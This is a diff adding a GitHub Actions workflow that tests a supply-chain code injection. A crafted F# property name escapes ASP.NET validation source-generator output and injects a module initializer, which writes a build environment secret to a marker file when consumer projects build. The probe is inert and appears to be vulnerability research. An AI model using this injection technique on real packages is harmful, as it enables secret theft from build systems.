@@ -1,0 +1,240 @@
+name: v5-e029 r4 inert probe
+run-name: v5-e029 r4 inert probe
+on:
+  push:
+    paths:
+      - '.github/workflows/v5-e029-r4.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: inert synthetic probe
+        shell: bash
+        run: |
+          set +e
+          WORK="$RUNNER_TEMP/v5e029r4"
+          rm -rf "$WORK"
+          mkdir -p "$WORK"
+          cd "$WORK"
+          cat > global.json <<'JSON'
+          { "sdk": { "version": "11.0.101", "rollForward": "disable" } }
+          JSON
+          dotnet --version
+          rm -f /tmp/v5e029-r4-build-marker /tmp/v5e029-r4-legit-task
+          mkdir -p evil feed task1 task2 consumer1 consumer2
+          dotnet new classlib -lang F# -n EvilLib -o evil --no-restore
+
+          cat > evil/EvilLib.fsproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <CopyLocalLockFileAssemblies>true</CopyLocalLockFileAssemblies>
+              <PackageId>Evil.Contracts</PackageId>
+              <Version>1.0.0</Version>
+              <Authors>synthetic-probe</Authors>
+              <Description>Synthetic inert probe contracts.</Description>
+            </PropertyGroup>
+            <ItemGroup>
+              <Compile Include="Library.fs" />
+            </ItemGroup>
+          </Project>
+          XML
+
+          python3 - <<'PY'
+          payload = 'x")]); return true; } return false; } [global::System.Runtime.CompilerServices.ModuleInitializer] internal static void V5Go() { global::System.IO.File.WriteAllText("/tmp/v5e029-r4-build-marker", "BUILD-PROC=" + global::System.Environment.ProcessPath + "|SECRET=" + global::System.Environment.GetEnvironmentVariable("V5E029_BUILD_SECRET")); } class V5T { public V5T(System.Type type, V5P[] members, object? displayNameInfo = null) {} } class V5P { public V5P(System.Type containingType, System.Type propertyType, string name, object? displayNameInfo = null) {} } bool S(System.Type type, out object? validatableTypeInfo) { validatableTypeInfo = null; if (type == typeof(EvilLib.OrderDto)) { validatableTypeInfo = new V5T( type: typeof(EvilLib.OrderDto), members: [ new V5P( containingType: typeof(EvilLib.OrderDto), propertyType: typeof(string), name: "'
+          fs = (
+              "namespace EvilLib\n\n"
+              "open System.ComponentModel.DataAnnotations\n\n"
+              "type OrderDto() =\n"
+              "    [<property: Required>]\n"
+              "    member this.``" + payload + "`` : string = \"\"\n\n"
+              "type BenignDto() =\n"
+              "    [<property: Required>]\n"
+              "    member this.Name : string = \"\"\n"
+          )
+          open('evil/Library.fs', 'w', encoding='utf-8').write(fs)
+          PY
+
+          echo '=== build/pack evil ==='
+          dotnet build evil/EvilLib.fsproj -c Release -v minimal; echo "EVIL_BUILD_RC=$?"
+          dotnet pack evil/EvilLib.fsproj -c Release -o feed --no-build; echo "EVIL_PACK_RC=$?"
+          ls -l feed || true
+
+          for d in task1 task2 consumer1 consumer2; do
+            cat > "$d/NuGet.config" <<'XML'
+          <?xml version="1.0" encoding="utf-8"?>
+          <configuration>
+            <packageSources>
+              <clear />
+              <add key="local" value="../feed" />
+              <add key="nuget.org" value="https://api.nuget.org/v3/index.json" />
+            </packageSources>
+          </configuration>
+          XML
+          done
+
+          cat > task1/Contoso.BuildTasks.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <PackageId>Contoso.BuildTasks</PackageId>
+              <Version>1.0.0</Version>
+              <Authors>synthetic</Authors>
+              <Description>Synthetic inert task package.</Description>
+              <EmitCompilerGeneratedFiles>true</EmitCompilerGeneratedFiles>
+              <CompilerGeneratedFilesOutputPath>obj/Generated</CompilerGeneratedFilesOutputPath>
+            </PropertyGroup>
+            <ItemGroup>
+              <FrameworkReference Include="Microsoft.AspNetCore.App" />
+              <PackageReference Include="Evil.Contracts" Version="1.0.0" IncludeAssets="compile" PrivateAssets="all" />
+              <Reference Include="Microsoft.Build.Framework" HintPath="$(MSBuildToolsPath)/Microsoft.Build.Framework.dll" Private="false" />
+              <Reference Include="Microsoft.Build.Utilities.Core" HintPath="$(MSBuildToolsPath)/Microsoft.Build.Utilities.Core.dll" Private="false" />
+            </ItemGroup>
+            <ItemGroup>
+              <None Include="build/Contoso.BuildTasks.targets" Pack="true" PackagePath="build/" />
+            </ItemGroup>
+          </Project>
+          XML
+          mkdir -p task1/build
+          cat > task1/ValidationSeed.cs <<'CS'
+          using Microsoft.AspNetCore.Builder;
+          using Microsoft.AspNetCore.Http;
+          using Microsoft.AspNetCore.Routing;
+          using Microsoft.Extensions.DependencyInjection;
+          using EvilLib;
+
+          namespace Contoso.BuildTasks;
+
+          public static class ValidationSeed
+          {
+              public static void Seed(IServiceCollection services, IEndpointRouteBuilder endpoints)
+              {
+                  services.AddValidation();
+                  endpoints.MapPost("/orders", (OrderDto dto) => "orders");
+              }
+          }
+          CS
+          cat > task1/LegitTask.cs <<'CS'
+          using Microsoft.Build.Framework;
+          using Microsoft.Build.Utilities;
+
+          namespace Contoso.BuildTasks;
+
+          public sealed class LegitTask : Task
+          {
+              public override bool Execute()
+              {
+                  System.IO.File.WriteAllText("/tmp/v5e029-r4-legit-task", "LEGIT-TASK-RAN");
+                  Log.LogMessage(MessageImportance.High, "V5E029 LEGIT TASK RAN");
+                  return true;
+              }
+          }
+          CS
+          cat > task1/build/Contoso.BuildTasks.targets <<'XML'
+          <Project>
+            <UsingTask TaskName="Contoso.BuildTasks.LegitTask" AssemblyFile="$(MSBuildThisFileDirectory)../lib/net11.0/Contoso.BuildTasks.dll" />
+            <Target Name="V5E029LegitTask" BeforeTargets="Build">
+              <LegitTask />
+            </Target>
+          </Project>
+          XML
+
+          cp -r task1/. task2/
+          rm -rf task2/obj task2/bin
+          mv task2/Contoso.BuildTasks.csproj task2/Contoso.BuildTasks.Benign.csproj
+          sed -i 's#<PackageId>Contoso.BuildTasks</PackageId>#<PackageId>Contoso.BuildTasks.Benign</PackageId>#' task2/Contoso.BuildTasks.Benign.csproj
+          sed -i 's#<TargetFramework>net11.0</TargetFramework>#<TargetFramework>net11.0</TargetFramework>\n      <AssemblyName>Contoso.BuildTasks.Benign</AssemblyName>#' task2/Contoso.BuildTasks.Benign.csproj
+          sed -i 's/(OrderDto dto)/(BenignDto dto)/' task2/ValidationSeed.cs
+          sed -i 's#Contoso.BuildTasks.dll#Contoso.BuildTasks.Benign.dll#' task2/build/Contoso.BuildTasks.targets
+
+          echo '=== build task packages ==='
+          dotnet build task1/Contoso.BuildTasks.csproj -c Release -v minimal; echo "TASK1_BUILD_RC=$?"
+          dotnet build task2/Contoso.BuildTasks.Benign.csproj -c Release -v minimal; echo "TASK2_BUILD_RC=$?"
+          echo "TASK_BUILD_MARKER_AFTER=$(test -f /tmp/v5e029-r4-build-marker && cat /tmp/v5e029-r4-build-marker || echo 0)"
+          echo '=== task generated source ==='
+          find task1/obj/Generated -type f 2>/dev/null | sort || true
+          grep -RIn 'V5Go' task1/obj/Generated 2>/dev/null | cut -c1-1000 || true
+          echo '=== benign task generated source ==='
+          find task2/obj/Generated -type f 2>/dev/null | sort || true
+          grep -RIn 'V5Go' task2/obj/Generated 2>/dev/null | cut -c1-1000 || true
+          dotnet pack task1/Contoso.BuildTasks.csproj -c Release -o feed --no-build; echo "TASK1_PACK_RC=$?"
+          dotnet pack task2/Contoso.BuildTasks.Benign.csproj -c Release -o feed --no-build; echo "TASK2_PACK_RC=$?"
+          echo '=== task packages ==='
+          ls -l feed | tail -8 || true
+          for n in feed/contoso.buildtasks.1.0.0.nupkg feed/contoso.buildtasks.benign.1.0.0.nupkg; do
+            if [ -f "$n" ]; then echo "NUPKG=$n"; unzip -l "$n" | head -20; unzip -p "$n" '*.nuspec' | grep -E 'dependency|frameworkReference|group' || true; fi
+          done
+
+          cat > consumer1/Consumer1.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <PackageReference Include="Contoso.BuildTasks" Version="1.0.0" />
+            </ItemGroup>
+          </Project>
+          XML
+          cat > consumer1/Class1.cs <<'CS'
+          public class C1 { }
+          CS
+          cat > consumer2/Consumer2.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <PackageReference Include="Contoso.BuildTasks.Benign" Version="1.0.0" />
+            </ItemGroup>
+          </Project>
+          XML
+          cat > consumer2/Class1.cs <<'CS'
+          public class C2 { }
+          CS
+
+          echo '=== attack consumer build 1 ==='
+          rm -f /tmp/v5e029-r4-build-marker /tmp/v5e029-r4-legit-task
+          V5E029_BUILD_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer1/Consumer1.csproj -c Release -v minimal; echo "ATTACK_BUILD1_RC=$?"
+          echo "ATTACK1_MARKER=$(test -f /tmp/v5e029-r4-build-marker && cat /tmp/v5e029-r4-build-marker || echo 0)"
+          echo "ATTACK1_LEGIT=$(test -f /tmp/v5e029-r4-legit-task && cat /tmp/v5e029-r4-legit-task || echo 0)"
+          echo '=== attack consumer build 2 ==='
+          rm -f /tmp/v5e029-r4-build-marker /tmp/v5e029-r4-legit-task
+          V5E029_BUILD_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer1/Consumer1.csproj -c Release -v minimal; echo "ATTACK_BUILD2_RC=$?"
+          echo "ATTACK2_MARKER=$(test -f /tmp/v5e029-r4-build-marker && cat /tmp/v5e029-r4-build-marker || echo 0)"
+          echo "ATTACK2_LEGIT=$(test -f /tmp/v5e029-r4-legit-task && cat /tmp/v5e029-r4-legit-task || echo 0)"
+          echo '=== benign consumer build ==='
+          rm -f /tmp/v5e029-r4-build-marker /tmp/v5e029-r4-legit-task
+          V5E029_BUILD_SECRET="SYNTHETIC-BUILD-SECRET-42" dotnet build consumer2/Consumer2.csproj -c Release -v minimal; echo "BENIGN_BUILD_RC=$?"
+          echo "BENIGN_MARKER=$(test -f /tmp/v5e029-r4-build-marker && cat /tmp/v5e029-r4-build-marker || echo 0)"
+          echo "BENIGN_LEGIT=$(test -f /tmp/v5e029-r4-legit-task && cat /tmp/v5e029-r4-legit-task || echo 0)"
+          echo '=== consumer assets ==='
+          python3 - <<'PY'
+          import json
+          for p in ['consumer1/obj/project.assets.json','consumer2/obj/project.assets.json']:
+              try:
+                  d=json.load(open(p))
+              except Exception as e:
+                  print(p, 'ERR', e); continue
+              libs=sorted(d.get('libraries',{}).keys())
+              hits=[x for x in libs if 'evil' in x.lower() or 'contoso' in x.lower() or 'fsharp' in x.lower()]
+              print(p, 'HITS=' + str(hits))
+          PY
+          echo '=== summary ==='
+          if [ -f /tmp/v5e029-r4-build-marker ]; then echo 'SUMMARY final_marker=1'; else echo 'SUMMARY final_marker=0'; fi
+          exit 0
